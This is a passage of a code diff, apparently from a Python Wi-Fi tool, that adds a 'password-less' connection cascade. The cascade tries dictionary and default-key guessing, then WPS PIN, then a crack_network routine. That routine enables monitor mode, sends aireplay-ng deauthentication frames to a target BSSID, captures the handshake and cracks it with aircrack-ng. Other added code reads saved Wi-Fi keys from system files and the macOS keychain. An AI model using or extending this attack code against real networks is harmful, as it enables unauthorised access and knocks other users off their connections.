+        Order: vault -> open/OWE -> dictionary keygen/defaults -> WPS
+        (push-button or PIN) -> optional external cracking tools. Returns
+        the winning result plus an ``attempts`` log for every strategy tried.
+        """
+        ssid = (ssid or "").strip()
+        if not ssid:
+            return {"ok": False, "ssid": ssid, "method": "",
+                    "message": "No SSID given", "attempts": []}
+        sec = str(security or "WPA2").upper()
+        attempts: list[dict[str, Any]] = []
+
+        def finished(method: str, result: dict[str, Any],
+                     password: str = "") -> dict[str, Any]:
+            out = dict(result)
+            out["ok"] = True
+            out["ssid"] = ssid
+            out["method"] = method
+            out["password"] = str(password or out.get("password") or "")
+            out["attempts"] = attempts
+            return out
+
+        def record(method: str, result: dict[str, Any]) -> None:
+            attempts.append({
+                "method": method,
+                "ok": bool(result.get("ok")),
+                "message": str(result.get("message") or result.get("status") or ""),
+            })
+
+        # 1. Credentials already known locally (vault, QR, platform store).
+        saved = self.lookup_saved_credential(ssid, bssid=bssid)
+        saved_pw = str((saved or {}).get("password") or "")
+        if (saved and saved_pw and not saved_pw.startswith("(")
+                and (saved or {}).get("status") != "ENCRYPTED"):
+            pw_arg = None if sec in ("OPEN", "OWE") else saved_pw
+            res = self.connect_to_network(ssid, pw_arg, security=sec)
+            record("vault", res)
+            if res.get("ok"):
+                return finished("vault", res, saved_pw)
+
+        # 2. Open or OWE (Enhanced Open) needs no password at all.
+        if sec in ("OPEN", "OWE"):
+            res = self.connect_to_network(ssid, None, security=sec)
+            record(sec.lower(), res)
+            if res.get("ok"):
+                return finished(sec.lower(), res)
+            return {
+                "ok": False, "ssid": ssid, "method": sec.lower(),
+                "password": "", "attempts": attempts,
+                "message": str(res.get("message") or
+                               "Could not join %s network" % sec),
+            }
+
+        # 3. Default/keygen/dictionary guesses.
+        dic = self.dictionary_connect(ssid, sec, max_tries=max_tries,
+                                      bssid=bssid)
+        record("dictionary", dic)
+        if dic.get("ok"):
+            return finished("dictionary", dic, str(dic.get("password") or ""))
+
+        # 4. WPS push-button or PIN (no password entry).
+        if allow_wps:
+            wps = self.connect_wps(ssid, pin=wps_pin, bssid=bssid,
+                                   timeout=wps_timeout)
+            record("wps", wps)
+            if wps.get("ok"):
+                return finished("wps", wps, str(wps.get("password") or ""))
+
+        # 5. Optional external handshake/PMKID cracking tools.
+        if allow_crack:
+            crack = self.crack_network(ssid, bssid=bssid, security=sec)
+            record("crack", crack)
+            if crack.get("ok"):
+                return finished("crack", crack,
+                                str(crack.get("password") or ""))
+
+        return {
+            "ok": False,
+            "ssid": ssid,
+            "method": "",
+            "password": "",
+            "attempts": attempts,
+            "message": ("All password-less strategies failed for %s. Last "
+                        "step: %s" % (
+                            ssid,
+                            str(attempts[-1].get("message") if attempts else ""))),
+        }
+
+    # -- external cracking-tool orchestration (Linux monitor mode) -----------
+    @staticmethod
+    def crack_tools() -> dict[str, bool]:
+        return {
+            tool: bool(shutil.which(tool))
+            for tool in ("aircrack-ng", "airodump-ng", "aireplay-ng",
+                         "airmon-ng", "reaver", "wash", "hashcat",
+                         "hcxdumptool", "hcxpcapngtool")
+        }
+
+    @staticmethod
+    def _parse_aircrack_key(output: str) -> str:
+        match = re.search(r"KEY FOUND!\s*\[\s*(.+?)\s*\]", output or "")
+        return match.group(1) if match else ""
+
+    def _make_crack_wordlist(self, ssid: str, bssid: str = "") -> str:
+        candidates = self.suggest_passwords(ssid or "", "WPA2", bssid=bssid)
+        fd, path = tempfile.mkstemp(prefix="fwfe1_wordlist_", suffix=".txt")
+        with os.fdopen(fd, "w", encoding="utf-8") as fh:
+            for pw in candidates:
+                fh.write(str(pw) + "\n")
+        return path
+
+    def crack_network(self, ssid: str = "", bssid: str = "",
+                      security: str = "WPA2", interface: str = "",
+                      wordlist: str = "", timeout: int = 120) -> dict[str, Any]:
+        """Capture a WPA handshake with aircrack-ng and crack it offline.
+
+        Requires Linux + monitor mode capable Wi-Fi + aircrack-ng package.
+        This is an optional extension: when tools are missing the result is
+        a clean ``status: no_tools`` payload instead of an exception.
+        """
+        tools = self.crack_tools()
+        if not IS_LINUX:
+            return {
+                "ok": False,
+                "status": "unsupported",
+                "tools": tools,
+                "message": ("Handshake/PMKID capture needs Linux monitor-mode "
+                            "tools (aircrack-ng suite)."),
+            }
+        required = ("aircrack-ng", "airodump-ng", "aireplay-ng", "airmon-ng")
+        missing = [tool for tool in required if not tools.get(tool)]
+        if missing:
+            return {
+                "ok": False,
+                "status": "no_tools",
+                "tools": tools,
+                "message": ("Missing cracking tools: %s"
+                            % ", ".join(missing)),
+            }
+        mac = _clean_mac(bssid)
+        if len(mac) != 12:
+            return {"ok": False, "status": "no_bssid", "tools": tools,
+                    "message": "A BSSID is required for handshake targeting."}
+        formatted = ":".join(mac[i:i + 2] for i in range(0, 12, 2)).lower()
+        iface = interface or self._default_wireless_interface()
+        if not iface:
+            return {"ok": False, "status": "no_interface", "tools": tools,
+                    "message": "No wireless interface found for monitor mode."}
+        created_wordlist = False
+        if wordlist and os.path.isfile(wordlist):
+            wordlist_path = wordlist
+        else:
+            wordlist_path = self._make_crack_wordlist(ssid, bssid)
+            created_wordlist = True
+        temp_dir = tempfile.mkdtemp(prefix="fwfe1_crack_",
+                                    dir=tempfile.gettempdir())
+        prefix = os.path.join(temp_dir, "capture")
+        mon = iface
+        proc: subprocess.Popen | None = None
+        try:
+            try:
+                _, out = self._run(["airmon-ng", "start", iface], timeout=20)
+                m = re.search(r"monitor mode enabled on\s+(\S+)", out)
+                if m:
+                    mon = m.group(1).strip()
+            except EngineError:
+                pass
+            try:
+                proc = subprocess.Popen(
+                    ["airodump-ng", "--bssid", formatted, "-w", prefix, mon],
+                    stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+                    creationflags=CREATE_NO_WINDOW,
+                )
+            except OSError as exc:
+                return {"ok": False, "status": "error",
+                        "message": "airodump-ng failed to start: %s" % exc}
+            time.sleep(3)
+            try:
+                self._run(["aireplay-ng", "--deauth", "5", "-a", formatted,
+                           mon], timeout=20)
+            except EngineError:
+                pass
+            deadline = time.time() + max(10, int(timeout))
+            cap = ""
+            while time.time() < deadline:
+                try:
+                    names = os.listdir(temp_dir)
+                except OSError:
+                    names = []
+                for name in names:
+                    if name.endswith((".cap", ".pcapng")):
+                        full = os.path.join(temp_dir, name)
+                        try:
+                            if os.path.getsize(full) > 0:
+                                cap = full
+                                break
+                        except OSError:
+                            continue
+                if cap:
+                    break
+                time.sleep(1)
+            try:
+                if proc.poll() is None:
+                    proc.terminate()
+                proc.wait(timeout=5)
+            except Exception:  # noqa: BLE001
+                try:
+                    proc.kill()
+                except Exception:  # noqa: BLE001
+                    pass
+            if not cap:
+                return {
+                    "ok": False,
+                    "status": "capture_failed",
+                    "message": ("No handshake/PMKID capture appeared within "
+                                "%ds." % timeout),
+                }
+            code, out = self._run(
+                ["aircrack-ng", "-w", wordlist_path, "-b", formatted, cap],
+                timeout=max(60, int(timeout)))
+            key = self._parse_aircrack_key(out)
+            if key:
+                return {
+                    "ok": True,
+                    "status": "cracked",
+                    "password": key,
+                    "method": "crack",
+                    "message": "Recovered WPA key from the captured handshake",
+                }
+            return {
+                "ok": False,
+                "status": "not_cracked",
+                "message": ("Handshake captured, but no wordlist password "
+                            "matched."),
+            }
+        finally:
+            if proc is not None and proc.poll() is None:
+                try:
+                    proc.terminate()
+                except Exception:  # noqa: BLE001
+                    pass
+            shutil.rmtree(temp_dir, ignore_errors=True)
+            if mon != iface:
+                try:
+                    self._run(["airmon-ng", "stop", mon], timeout=15)
+                except EngineError:
+                    pass
+            if created_wordlist:
+                try:
+                    os.remove(wordlist_path)
+                except OSError:
+                    pass
+
+    def _connect_windows(self, ssid: str, password: str | None,
+                         security: str | None = None) -> dict[str, Any]:
+        xml = self._windows_profile_xml(ssid, password, security)
         fd, path = tempfile.mkstemp(suffix=".xml", prefix="fwfe1_profile_")
         try:
             with os.fdopen(fd, "w", encoding="utf-8") as fh:
@@ -1474,12 +2257,19 @@ class WiFiEngine:
             except OSError:
                 pass
 
-    def _connect_android(self, ssid: str,
-                         password: str | None) -> dict[str, Any]:
+    def _connect_android(self, ssid: str, password: str | None,
+                         security: str | None = None) -> dict[str, Any]:
+        sec = str(security or "").upper()
         if not self._jnius_ok():
+            shizuku = self._connect_android_shizuku(ssid, password, sec)
+            if shizuku is not None:
+                return shizuku
             return {"ok": False, "ssid": ssid, "message": "pyjnius unavailable"}
         activity = self._get_android_activity()
         if activity is None:
+            shizuku = self._connect_android_shizuku(ssid, password, sec)
+            if shizuku is not None:
+                return shizuku
             return {"ok": False, "ssid": ssid, "message": "No Android activity"}
         try:
             from jnius import autoclass  # noqa: PLC0415
@@ -1489,6 +2279,14 @@ class WiFiEngine:
             config.SSID = '"%s"' % ssid
             if password:
                 config.preSharedKey = '"%s"' % password
+            elif sec == "OWE":
+                try:
+                    key_mgmt = autoclass(
+                        "android.net.wifi.WifiConfiguration$KeyMgmt")
+                    config.allowedKeyManagement.clear()
+                    config.allowedKeyManagement.put(int(key_mgmt.OWE), True)
+                except Exception:  # noqa: BLE001
+                    pass
             network_id = wifi.addNetwork(config)
             if network_id is None or int(network_id) < 0:
                 return {"ok": False, "ssid": ssid,
@@ -1500,23 +2298,323 @@ class WiFiEngine:
         except Exception as exc:  # noqa: BLE001
             return {"ok": False, "ssid": ssid, "message": str(exc)[:160]}
 
+    def _connect_android_shizuku(self, ssid: str, password: str | None,
+                                 security: str = "") -> dict[str, Any] | None:
+        """Connect via Shizuku (``rish -c 'cmd wifi connect-network ...'``)."""
+        rish = shutil.which("rish")
+        if not rish:
+            return None
+        sec = (security or "").upper()
+        if sec == "OWE":
+            mode = "owe"
+        elif sec == "WPA3":
+            mode = "wpa3"
+        elif password:
+            mode = "wpa2"
+        elif sec == "OPEN" or not password:
+            mode = "open"
+        else:
+            mode = "wpa2"
+        quoted_ssid = ssid.replace("'", "'\\''")
+        command = "cmd wifi connect-network '%s' %s" % (quoted_ssid, mode)
+        if password and mode in ("wpa2", "wpa3"):
+            quoted_pw = str(password).replace("'", "'\\''")
+            command += " '%s'" % quoted_pw
+        try:
+            code, out = self._run([rish, "-c", command], timeout=30)
+        except EngineError as exc:
+            return {"ok": False, "ssid": ssid, "message": str(exc)[:160]}
+        text = out.strip()
+        ok = code == 0 and "failed" not in text.lower()
+        return {
+            "ok": ok,
+            "ssid": ssid,
+            "message": (text[:160] or ("Connected to %s via Shizuku" % ssid))
+            if ok else (text[:160] or "Shizuku cmd wifi connect failed"),
+        }
+
+    def _connect_linux(self, ssid: str, password: str | None,
+                       security: str | None = None) -> dict[str, Any]:
+        """Connect with NetworkManager (nmcli). Open/OWE need no password."""
+        if not shutil.which("nmcli"):
+            return {
+                "ok": False,
+                "ssid": ssid,
+                "message": ("nmcli not found. Install NetworkManager to connect "
+                            "on Linux; connect is built in on the Windows and "
+                            "Android builds."),
+            }
+        sec = str(security or "").upper()
+        cmd = ["nmcli", "dev", "wifi", "connect", ssid]
+        if password and sec not in ("OPEN", "OWE"):
+            cmd += ["password", str(password)]
+        try:
+            code, out = self._run(cmd, timeout=45)
+        except EngineError as exc:
+            return {"ok": False, "ssid": ssid, "message": str(exc)[:160]}
+        if code != 0:
+            return {"ok": False, "ssid": ssid,
+                    "message": (out.strip()[:160] or "nmcli connect failed")}
+        return {
+            "ok": True,
+            "ssid": ssid,
+            "message": ("Connected to %s via NetworkManager" % ssid),
+        }
+
+    def _connect_macos(self, ssid: str, password: str | None,
+                       security: str | None = None) -> dict[str, Any]:
+        """Connect with macOS ``networksetup`` (no password for open/OWE)."""
+        if not shutil.which("networksetup"):
+            return {
+                "ok": False,
+                "ssid": ssid,
+                "message": "networksetup unavailable on this macOS host",
+            }
+        device = self._macos_wifi_device()
+        sec = str(security or "").upper()
+        cmd = ["networksetup", "-setairportnetwork", device, ssid]
+        if password and sec not in ("OPEN", "OWE"):
+            cmd.append(str(password))
+        try:
+            code, out = self._run(cmd, timeout=45)
+        except EngineError as exc:
+            return {"ok": False, "ssid": ssid, "message": str(exc)[:160]}
+        text = out.strip()
+        ok = code == 0 and "failed" not in text.lower()
+        return {
+            "ok": ok,
+            "ssid": ssid,
+            "message": text[:160] if text else (
+                "Connected to %s via networksetup" % ssid if ok
+                else "networksetup could not connect"),
+        }
+
     @staticmethod
-    def _windows_profile_xml(ssid: str, password: str | None) -> str:
-        """Build a minimal WLAN profile XML for netsh (open or WPA2-Personal)."""
+    def _macos_wifi_device() -> str:
+        try:
+            code, out = WiFiEngine._run_static(
+                ["networksetup", "-listallhardwareports"], timeout=10)
+        except Exception:  # noqa: BLE001
+            code, out = 1, ""
+        if code == 0:
+            blocks = out.split("\n\n")
+            for block in blocks:
+                if "Wi-Fi" in block or "AirPort" in block:
+                    m = re.search(r"Device:\s*(\S+)", block)
+                    if m:
+                        return m.group(1)
+        return "en0"
+
+    @staticmethod
+    def _run_static(cmd: list[str], timeout: int = 20) -> tuple[int, str]:
+        try:
+            proc = subprocess.run(
+                cmd, capture_output=True, timeout=timeout, check=False,
+                creationflags=CREATE_NO_WINDOW,
+            )
+        except Exception as exc:  # noqa: BLE001
+            raise EngineError("Cannot run %s: %s" % (cmd[0], exc)) from exc
+        raw = (proc.stdout or b"") + (proc.stderr or b"")
+        return proc.returncode, WiFiEngine._decode(raw)
+
+    def connect_wps(self, ssid: str = "", pin: str | None = None,
+                    bssid: str = "", timeout: int = 45) -> dict[str, Any]:
+        """Connect with WPS (push-button or PIN) - no Wi-Fi password needed.
+
+        Linux: ``wpa_cli wps_pbc`` / ``wpa_cli wps_pin`` then poll status.
+        Android/Termux (Shizuku): ``cmd wifi start-wps-pbc|start-wps-pin``.
+        Windows: returns unsupported guidance (WLAN API has no WPS verb).
+        """
+        if IS_ANDROID:
+            return self._connect_wps_android(pin)
+        if IS_LINUX:
+            return self._connect_wps_linux(ssid, pin, bssid, timeout)
+        if IS_WINDOWS:
+            return {
+                "ok": False,
+                "status": "unsupported",
+                "ssid": ssid,
+                "message": ("Windows WLAN API has no WPS verb. Press the "
+                            "router's WPS button, then connect, or use a "
+                            "Linux/Android host for WPS PBC/PIN."),
+            }
+        if IS_MACOS:
+            return {
+                "ok": False,
+                "status": "unsupported",
+                "ssid": ssid,
+                "message": "WPS PBC/PIN is driven through wpa_cli on Linux or "
+                           "cmd wifi on Android/Termux.",
+            }
+        return {
+            "ok": False,
+            "status": "unsupported",
+            "ssid": ssid,
+            "message": "WPS is supported on Linux and Android/Termux hosts.",
+        }
+
+    def _connect_wps_linux(self, ssid: str, pin: str | None,
+                           bssid: str, timeout: int = 45) -> dict[str, Any]:
+        wpa_cli = shutil.which("wpa_cli")
+        if not wpa_cli:
+            return {
+                "ok": False,
+                "status": "unsupported",
+                "ssid": ssid,
+                "message": "WPS needs wpa_cli (install wpasupplicant).",
+            }
+        interface = self._default_wireless_interface() or "wlan0"
+        base = [wpa_cli, "-i", interface]
+        if pin:
+            target = _clean_mac(bssid)
+            if len(target) == 12:
+                target = ":".join(target[i:i + 2]
+                                  for i in range(0, 12, 2)).lower()
+            else:
+                target = "any"
+            cmd = base + ["wps_pin", target, str(pin)]
+            mode = "wps_pin"
+        else:
+            cmd = base + ["wps_pbc"]
+            mode = "wps_pbc"
+        try:
+            code, out = self._run(cmd, timeout=15)
+        except EngineError as exc:
+            return {"ok": False, "status": "error", "ssid": ssid,
+                    "message": str(exc)[:160]}
+        if code != 0 or "FAIL" in out.upper():
+            return {
+                "ok": False,
+                "status": "error",
+                "ssid": ssid,
+                "message": (out.strip()[:160] or "wpa_cli rejected the WPS command"),
+            }
+        deadline = time.time() + max(0, int(timeout))
+        status = {}
+        while True:
+            remaining = deadline - time.time()
+            if remaining < 0:
+                break
+            try:
+                _, stat_out = self._run(base + ["status"], timeout=10)
+            except EngineError:
+                stat_out = ""
+            status = self._parse_wpa_cli_status(stat_out)
+            if status.get("wpa_state") == "COMPLETED":
+                break
+            if timeout <= 0:
+                break
+            time.sleep(min(1.0, max(0.05, remaining)))
+        connected = status.get("wpa_state") == "COMPLETED"
+        password = ""
+        connected_ssid = status.get("ssid") or ssid
+        if connected:
+            try:
+                net_id = str(status.get("id") or "0")
+                _, psk_out = self._run(base + ["get_network", net_id, "psk"],
+                                       timeout=10)
+                psk = psk_out.strip()
+                if psk and "FAIL" not in psk.upper():
+                    password = psk
+            except EngineError:
+                pass
+        return {
+            "ok": connected,
+            "status": "connected" if connected else "pending_or_failed",
+            "ssid": connected_ssid,
+            "password": password,
+            "method": mode,
+            "message": ("Connected via WPS %s" % ("push button" if mode == "wps_pbc"
+                                                  else "PIN"))
+            if connected else
+            ("WPS %s triggered; press the router WPS button if not already "
+             "done, then check Wi-Fi" % ("push button" if mode == "wps_pbc"
+                                          else "PIN")),
+        }
+
+    def _connect_wps_android(self, pin: str | None) -> dict[str, Any]:
+        rish = shutil.which("rish")
+        if not rish:
+            return {
+                "ok": False,
+                "status": "unsupported",
+                "message": ("WPS on Android/Termux needs Shizuku (rish) and "
+                            "Android 11+ cmd wifi support."),
+            }
+        command = "cmd wifi " + (
+            "start-wps-pin %s" % pin if pin else "start-wps-pbc")
+        try:
+            code, out = self._run([rish, "-c", command], timeout=20)
+        except EngineError as exc:
+            return {"ok": False, "status": "error", "message": str(exc)[:160]}
+        return {
+            "ok": code == 0,
+            "status": "connected" if code == 0 else "error",
+            "method": "wps_pin" if pin else "wps_pbc",
+            "message": (out.strip()[:160] or "WPS command sent"),
+        }
+
+    @staticmethod
+    def _parse_wpa_cli_status(output: str) -> dict[str, str]:
+        info: dict[str, str] = {}
+        for line in (output or "").splitlines():
+            if "=" in line:
+                key, _, value = line.partition("=")
+                info[key.strip()] = value.strip()
+        ssid = info.get("ssid", "")
+        if ssid.startswith('"') and ssid.endswith('"'):
+            info["ssid"] = ssid[1:-1]
+        return info
+
+    def _default_wireless_interface(self) -> str | None:
+        """Best-effort wireless interface discovery (Linux/Android)."""
+        try:
+            if shutil.which("iw"):
+                _, out = self._run(["iw", "dev"], timeout=5)
+                m = re.search(r"Interface\s+(\S+)", out)
+                if m:
+                    return m.group(1)
+        except EngineError:
+            pass
+        try:
+            if shutil.which("nmcli"):
+                _, out = self._run(
+                    ["nmcli", "-t", "-f", "DEVICE,TYPE", "device"], timeout=5)
+                for line in out.splitlines():
+                    dev, _, kind = line.partition(":")
+                    if kind.strip() == "wifi" and dev.strip():
+                        return dev.strip()
+        except EngineError:
+            pass
+        return None
+
+    @staticmethod
+    def _windows_profile_xml(ssid: str, password: str | None,
+                             security: str | None = None) -> str:
+        """Build a minimal WLAN profile XML for netsh (open, OWE, WPA2/WPA3)."""
         def esc(text: str) -> str:
             return (text.replace("&", "&amp;").replace("<", "&lt;")
                         .replace(">", "&gt;"))
 
+        sec = str(security or "").upper()
         if password:
-            security = (
+            auth = "WPA3SAE" if sec == "WPA3" else "WPA2PSK"
+            security_xml = (
                 "<security>"
-                "<authentication>WPA2PSK</authentication>"
+                "<authentication>%s</authentication>"
                 "<encryption>AES</encryption>"
                 "<keyMaterial>%s</keyMaterial>"
-                "</security>" % esc(password)
+                "</security>" % (auth, esc(password))
+            )
+        elif sec == "OWE":
+            security_xml = (
+                "<security>"
+                "<authentication>OWE</authentication>"
+                "<encryption>AES</encryption>"
+                "</security>"
             )
         else:
-            security = (
+            security_xml = (
                 "<security>"
                 "<authentication>open</authentication>"
                 "<encryption>none</encryption>"
@@ -1529,7 +2627,7 @@ class WiFiEngine:
             "<name>%s</name>"
             "<SSIDConfig><SSID><name>%s</name></SSID></SSIDConfig>"
             "%s"
-            "</WLANProfile>" % (esc(ssid), esc(ssid), security)
+            "</WLANProfile>" % (esc(ssid), esc(ssid), security_xml)
         )
 
     def _creds_windows(self) -> list[dict[str, Any]]:
@@ -1856,23 +2954,157 @@ class WiFiEngine:
         return results
 
     def _creds_linux(self) -> list[dict[str, Any]]:
-        if not shutil.which("nmcli"):
-            raise EngineError("Install NetworkManager to read saved keys.")
-        _, out = self._run(
-            ["nmcli", "-s", "-t", "-f", "NAME,TYPE", "connection", "show"]
-        )
-        results = []
-        for line in out.splitlines():
-            name, _, kind = line.partition(":")
-            if kind.strip() != "802-11-wireless":
+        results: list[dict[str, Any]] = []
+        if shutil.which("nmcli"):
+            try:
+                _, out = self._run(
+                    ["nmcli", "-s", "-t", "-f", "NAME,TYPE",
+                     "connection", "show"]
+                )
+                for line in out.splitlines():
+                    name, _, kind = line.partition(":")
+                    if kind.strip() != "802-11-wireless":
+                        continue
+                    _, dump = self._run(
+                        ["nmcli", "-s", "-t", "connection", "show", name])
+                    psk = re.search(
+                        r"^802-11-wireless-security\.psk:(.*)$", dump,
+                        re.MULTILINE)
+                    results.append({"ssid": name,
+                                    "password": psk.group(1) if psk
+                                    else "(no key)",
+                                    "security": "WPA2"})
+            except EngineError:
+                results = []
+        if results:
+            return results
+
+        # Fallback: readable NetworkManager keyfiles / wpa_supplicant.conf.
+        nm_dir = "/etc/NetworkManager/system-connections"
+        try:
+            if os.path.isdir(nm_dir) and os.access(nm_dir, os.R_OK):
+                for filename in sorted(os.listdir(nm_dir)):
+                    full = os.path.join(nm_dir, filename)
+                    try:
+                        with open(full, "r", encoding="utf-8",
+                                  errors="replace") as fh:
+                            row = self._parse_nmconnection(fh.read())
+                    except OSError:
+                        continue
+                    if row:
+                        results.append(row)
+        except OSError:
+            pass
+        for conf_path in ("/etc/wpa_supplicant/wpa_supplicant.conf",
+                          "/etc/wpa_supplicant.conf"):
+            try:
+                if not (os.path.isfile(conf_path)
+                        and os.access(conf_path, os.R_OK)):
+                    continue
+                with open(conf_path, "r", encoding="utf-8",
+                          errors="replace") as fh:
+                    for row in self._parse_supplicant(fh.read()):
+                        results.append({
+                            "ssid": row["ssid"],
+                            "password": row["password"],
+                            "security": row["security"],
+                        })
+            except OSError:
                 continue
-            _, dump = self._run(["nmcli", "-s", "-t", "connection", "show", name])
-            psk = re.search(r"^802-11-wireless-security\.psk:(.*)$", dump,
-                            re.MULTILINE)
-            results.append({"ssid": name,
-                            "password": psk.group(1) if psk else "(no key)",
-                            "security": "WPA2"})
-        return results
+        if results:
+            return results
+        raise EngineError(
+            "No readable saved keys found. Install NetworkManager (nmcli), "
+            "or make /etc/NetworkManager/system-connections readable.")
+
+    @staticmethod
+    def _parse_nmconnection(text: str) -> dict[str, Any] | None:
+        """Parse a NetworkManager .nmconnection keyfile."""
+        section = ""
+        ssid = ""
+        psk = ""
+        for raw in (text or "").splitlines():
+            line = raw.strip()
+            if not line or line.startswith(("#", ";")):
+                continue
+            if line.startswith("[") and line.endswith("]"):
+                section = line[1:-1].strip().lower()
+                continue
+            if "=" not in line:
+                continue
+            key, _, value = line.partition("=")
+            key = key.strip()
+            value = value.strip()
+            if section == "wifi" and key in ("ssid", "ssid-raw"):
+                if value.startswith(";"):
+                    try:
+                        ssid = bytes.fromhex(value[1:]).decode("utf-8",
+                                                               "replace")
+                    except ValueError:
+                        ssid = value
+                else:
+                    ssid = value
+            elif section == "wifi-security" and key == "psk":
+                psk = value
+        if not ssid:
+            return None
+        return {
+            "ssid": ssid,
+            "password": psk or "(no key)",
+            "security": "WPA2" if psk else "OPEN",
+        }
+
+    @staticmethod
+    def _parse_macos_preferred_networks(output: str) -> list[str]:
+        names: list[str] = []
+        for raw in (output or "").splitlines():
+            line = raw.strip()
+            if not line:
+                continue
+            low = line.lower()
+            if (low.startswith("preferred networks on")
+                    or low.startswith("there are no preferred")):
+                continue
+            if line not in names:
+                names.append(line)
+        return names
+
+    def _creds_macos(self) -> list[dict[str, Any]]:
+        """Read saved macOS Wi-Fi passwords from the login/System keychain."""
+        if not shutil.which("networksetup"):
+            raise EngineError("networksetup unavailable on this macOS host.")
+        device = self._macos_wifi_device()
+        code, out = self._run(
+            ["networksetup", "-listpreferredwirelessnetworks", device],
+            timeout=15)
+        if code != 0:
+            raise EngineError("networksetup could not list preferred networks.")
+        names = self._parse_macos_preferred_networks(out)
+        results: list[dict[str, Any]] = []
+        for ssid in names:
+            password = ""
+            if shutil.which("security"):
+                try:
+                    sc, so = self._run(
+                        ["security", "find-generic-password",
+                         "-D", "AirPort network password",
+                         "-a", ssid, "-w"], timeout=10)
+                    if sc == 0:
+                        lines = [ln.strip() for ln in so.splitlines()
+                                 if ln.strip()]
+                        password = lines[-1] if lines else ""
+                except EngineError:
+                    password = ""
+            results.append({
+                "ssid": ssid,
+                "password": password or "(no key)",
+                "security": "WPA2" if password else "OPEN",
+            })
+        if not results:
+            raise EngineError(
+                "macOS preferred networks list is empty - no saved Wi-Fi "
+                "profiles to read.")
+        return sorted(results, key=lambda r: r["ssid"].lower())
 
     # -- QR recovery ---------------------------------------------------------
     def _screenshot_dirs(self) -> list[str]:
@@ -2097,6 +3329,177 @@ class WiFiEngine:
                          "nopass": "OPEN"}.get(fields.get("T", ""), "WPA2"),
             "hidden": fields.get("H", "").lower() == "true",
         }
+
+    @staticmethod
+    def parse_dpp_qr(payload: str) -> dict[str, Any]:
+        """Parse a Wi-Fi Easy Connect (DPP) QR payload (DPP:C:...;K:...;;)."""
+        text = str(payload or "").strip()
+        if not text.upper().startswith("DPP:"):
+            return {}
+        fields: dict[str, str] = {}
+        for part in text.split(";"):
+            if ":" in part:
+                key, _, value = part.partition(":")
+                fields[key.strip().upper()] = value.strip()
+        return {
+            "kind": "dpp",
+            "raw": text,
+            "channel": fields.get("C", ""),
+            "public_key": fields.get("K", ""),
+            "mac": fields.get("M", ""),
+            "info": fields.get("I", ""),
+        }
+
+    def decode_qr_image(self, path: str) -> dict[str, Any]:
+        """Decode a Wi-Fi QR from any image file path (or DPP QR)."""
+        payload = self.decode_qr(path)
+        if not payload:
+            return {"ok": False, "status": "no_qr",
+                    "message": "No readable QR code in %s" % path}
+        upper = payload.upper()
+        if upper.startswith("DPP:"):
+            return {"ok": True, "status": "dpp",
+                    "dpp": self.parse_dpp_qr(payload), "raw": payload}
+        if not upper.startswith("WIFI:"):
+            return {"ok": False, "status": "not_wifi",
+                    "message": "Decoded QR is not a Wi-Fi or DPP credential."}
+        entry = self.parse_wifi_qr(payload)
+        if entry.get("ssid"):
+            try:
+                self.save_local_credential(
+                    entry["ssid"], entry.get("password", ""),
+                    entry.get("security", "WPA2"), source="qr")
+            except EngineError:
+                pass
+        return {"ok": True, "status": "decoded", "entry": entry}
+
+    @staticmethod
+    def _security_from_auth(auth: str) -> str:
+        value = str(auth or "").strip().upper()
+        if value == "OPEN":
+            return "OPEN"
+        if value == "OWE":
+            return "OWE"
+        if "WPA3" in value or "SAE" in value:
+            return "WPA3"
+        if "WPA2" in value or "RSN" in value:
+            return "WPA2"
+        if value in ("SHARED", "WEP"):
+            return "WEP"
+        if "WPA" in value:
+            return "WPA"
+        return WiFiEngine._classify(value or "OPEN")
+
+    @classmethod
+    def parse_windows_profile_xml(cls, xml: str) -> dict[str, Any] | None:
+        """Parse an exported Windows WLAN profile XML (netsh key=clear)."""
+        try:
+            root = ET.fromstring(xml)
+        except ET.ParseError:
+            return None
+
+        def local(tag: str) -> str:
+            return str(tag).rsplit("}", 1)[-1]
+
+        profile_name = ""
+        ssid = ""
+        key = ""
+        auth = ""
+        for child in list(root):
+            if local(child.tag) == "name" and (child.text or "").strip():
+                profile_name = (child.text or "").strip()
+        for elem in root.iter():
+            tag = local(elem.tag)
+            if tag == "SSID":
+                for child in list(elem):
+                    if local(child.tag) == "name":
+                        text = (child.text or "").strip()
+                        if text:
+                            ssid = text
+            elif tag == "keyMaterial":
+                key = (elem.text or "").strip()
+            elif tag == "authentication":
+                auth = (elem.text or "").strip()
+        ssid = ssid or profile_name
+        if not ssid:
+            return None
+        return {
+            "ssid": ssid,
+            "password": key,
+            "security": cls._security_from_auth(auth),
+        }
+
+    def import_credentials_from_text(self, text: str,
+                                     hint: str = "") -> list[dict[str, Any]]:
+        """Import credentials from Windows XML, wpa_supplicant, JSON, or
+        Android WifiConfigStore XML and store them in the local vault."""
+        raw = str(text or "")
+        rows: list[dict[str, Any]] = []
+        lower = raw.lstrip().lower()
+        hint_l = str(hint or "").lower()
+        try:
+            if lower.startswith("<"):
+                if ("wificonfigstore" in lower
+                        or ('<string name="ssid">' in lower
+                            and "<network>" in lower)):
+                    rows = self._parse_wifi_config_store(raw)
+                else:
+                    row = self.parse_windows_profile_xml(raw)
+                    if row:
+                        rows = [row]
+            elif hint_l.endswith(".conf") or "network={" in raw:
+                rows = self._parse_supplicant(raw)
+            elif lower.startswith(("{", "[")):
+                data = json.loads(raw)
+                if isinstance(data, dict):
+                    if "ssid" in data:
+                        items = [data]
+                    else:
+                        items = [v for v in data.values()
+                                 if isinstance(v, dict)]
+                elif isinstance(data, list):
+                    items = [v for v in data if isinstance(v, dict)]
+                else:
+                    items = []
+                rows = [{
+                    "ssid": str(item.get("ssid") or ""),
+                    "password": str(item.get("password") or ""),
+                    "security": str(item.get("security") or "WPA2"),
+                } for item in items if item.get("ssid")]
+            else:
+                row = self.parse_windows_profile_xml(raw)
+                if row:
+                    rows = [row]
+                else:
+                    rows = self._parse_supplicant(raw)
+        except (ValueError, ET.ParseError):
+            rows = []
+
+        saved: list[dict[str, Any]] = []
+        for row in rows:
+            ssid = str(row.get("ssid") or "").strip()
+            password = str(row.get("password") or "")
+            if not ssid:
+                continue
+            if password.startswith("("):
+                password = ""
+            security = str(row.get("security") or "WPA2")
+            try:
+                saved.append(self.save_local_credential(
+                    ssid, password, security=security, source="import"))
+            except EngineError:
+                continue
+        if not saved:
+            raise EngineError("No importable Wi-Fi credentials recognized.")
+        return saved
+
+    def import_credentials_from_file(self, path: str) -> list[dict[str, Any]]:
+        try:
+            with open(path, "r", encoding="utf-8", errors="replace") as fh:
+                text = fh.read()
+        except OSError as exc:
+            raise EngineError("Cannot read %s: %s" % (path, exc)) from exc
